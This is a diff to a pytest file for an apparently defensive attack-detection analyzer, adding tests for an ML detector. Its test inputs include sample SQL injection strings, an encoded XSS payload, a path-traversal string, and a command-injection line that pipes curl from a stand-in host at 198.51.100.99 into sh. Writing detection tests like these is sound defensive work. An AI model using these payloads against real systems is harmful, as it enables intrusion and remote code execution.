@@ -11,6 +11,7 @@ sys.path.insert(0, str(Path(__file__).resolve().parents[1]))
 
 import correlation  # noqa: E402
 import database  # noqa: E402
+import ml_detector  # noqa: E402
 from analyzer import analyze_event  # noqa: E402
 
 BROWSER_UA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/120.0 Safari/537.36"
@@ -239,7 +240,7 @@ def test_analyzer_classification(service, endpoint, payload, attack_type, mitre_
 
 def test_analyzer_returns_expected_keys():
     result = analyze_event("HTTP", "GET /", "", BROWSER_UA)
-    assert set(result) == {"attack_type", "mitre_id", "kill_chain_stage", "cwe_id", "risk_score"}
+    assert set(result) == {"attack_type", "mitre_id", "kill_chain_stage", "cwe_id", "risk_score", "ml_score"}
 
 
 @pytest.mark.parametrize("endpoint, payload, stage", [
@@ -303,6 +304,101 @@ def test_benign_requests_stay_low_risk(endpoint, payload):
 @pytest.mark.parametrize("endpoint, payload", [(None, None), ("", ""), ("   ", "")])
 def test_analyzer_handles_empty_input(endpoint, payload):
     result = analyze_event("HTTP", endpoint, payload, None)
+    assert result["attack_type"] == "Normal / Recon"
+
+
+@pytest.mark.parametrize("use_ml", [True, False])
+@pytest.mark.parametrize("endpoint, payload", [
+    ("GET /health?q=how+much+sleep+(8+hours)", ""),
+    ("POST /comment", "form: text=Great article -- thanks!"),
+    ("GET /blog/configuring-nginx-reverse-proxy", ""),
+])
+def test_fixed_false_positives_stay_normal(endpoint, payload, use_ml):
+    result = analyze_event("HTTP", endpoint, payload, BROWSER_UA, use_ml=use_ml)
+    assert result["attack_type"] == "Normal / Recon"
+
+
+@pytest.mark.parametrize("endpoint, payload, attack_type", [
+    ("GET /item?id=1 AND sleep(5)", "", "SQL Injection"),
+    ("POST /login", "form: username=admin'--&password=x", "SQL Injection"),
+    ("GET /config.php", "", "Directory Probing"),
+])
+def test_tightened_rules_still_catch_attacks(endpoint, payload, attack_type):
+    result = analyze_event("HTTP", endpoint, payload, BROWSER_UA, use_ml=False)
+    assert result["attack_type"] == attack_type
+
+
+# ML detector
+
+OBFUSCATED_PAYLOADS = [
+    "GET /view?doc=%253Cimg%2520src%253Dx%2520onpointerdown%253Deval(atob('ZmV0Y2goMSk='))%253E",
+    "GET /api/run?task=report%0acurl%20-s%20http://198.51.100.99/p.sh|sh",
+    "GET /static/..%c0%af..%c0%af..%c0%afetc%c0%afgroup",
+]
+BENIGN_QUERIES = [
+    "GET /search?q=garden+tools",
+    "GET /category/books?page=3",
+    "GET /help/articles/reset-email",
+]
+
+
+def test_ml_proba_is_float_in_unit_interval():
+    for text in OBFUSCATED_PAYLOADS + BENIGN_QUERIES + ["", "   "]:
+        score = ml_detector.predict_malicious_proba(text)
+        assert isinstance(score, float)
+        assert 0.0 <= score <= 1.0
+
+
+def test_ml_proba_is_deterministic():
+    for text in OBFUSCATED_PAYLOADS + BENIGN_QUERIES:
+        scores = {ml_detector.predict_malicious_proba(text) for _ in range(3)}
+        assert len(scores) == 1
+
+
+def test_ml_retraining_is_reproducible():
+    texts, labels = ml_detector.training_corpus()
+    first = ml_detector.build_pipeline().fit(texts, labels)
+    second = ml_detector.build_pipeline().fit(texts, labels)
+    sample = OBFUSCATED_PAYLOADS + BENIGN_QUERIES
+    assert first.predict_proba(sample).tolist() == second.predict_proba(sample).tolist()
+
+
+def test_ml_scores_obfuscated_above_benign():
+    lowest_attack = min(ml_detector.predict_malicious_proba(text) for text in OBFUSCATED_PAYLOADS)
+    highest_benign = max(ml_detector.predict_malicious_proba(text) for text in BENIGN_QUERIES)
+    assert lowest_attack > highest_benign
+
+
+def test_use_ml_false_bypasses_detector(monkeypatch):
+    def fail(_text):
+        raise AssertionError("ML detector must not be called when use_ml=False")
+
+    monkeypatch.setattr(ml_detector, "predict_malicious_proba", fail)
+    result = analyze_event("HTTP", OBFUSCATED_PAYLOADS[0], "", BROWSER_UA, use_ml=False)
+    assert result["ml_score"] == 0.0
+    assert result["attack_type"] != "ML Anomaly"
+
+
+def test_ml_fallback_classifies_when_rules_miss(monkeypatch):
+    monkeypatch.setattr(ml_detector, "predict_malicious_proba", lambda _text: 0.97)
+    result = analyze_event("HTTP", "GET /search?q=garden+tools", "", BROWSER_UA)
+    assert result["attack_type"] == "ML Anomaly"
+    assert result["mitre_id"] == "T1027"
+    assert result["cwe_id"] == "CWE-20"
+    assert result["kill_chain_stage"] == "Exploitation"
+    assert 55 <= result["risk_score"] <= 85
+    assert result["ml_score"] == 0.97
+
+
+def test_ml_does_not_override_rule_match(monkeypatch):
+    monkeypatch.setattr(ml_detector, "predict_malicious_proba", lambda _text: 0.99)
+    result = analyze_event("SSH", "whoami", "whoami", BROWSER_UA)
+    assert result["attack_type"] == "Command Injection"
+
+
+def test_ml_below_threshold_stays_normal(monkeypatch):
+    monkeypatch.setattr(ml_detector, "predict_malicious_proba", lambda _text: ml_detector.DEFAULT_THRESHOLD - 0.01)
+    result = analyze_event("HTTP", "GET /search?q=garden+tools", "", BROWSER_UA)
     assert result["attack_type"] == "Normal / Recon"
 
 
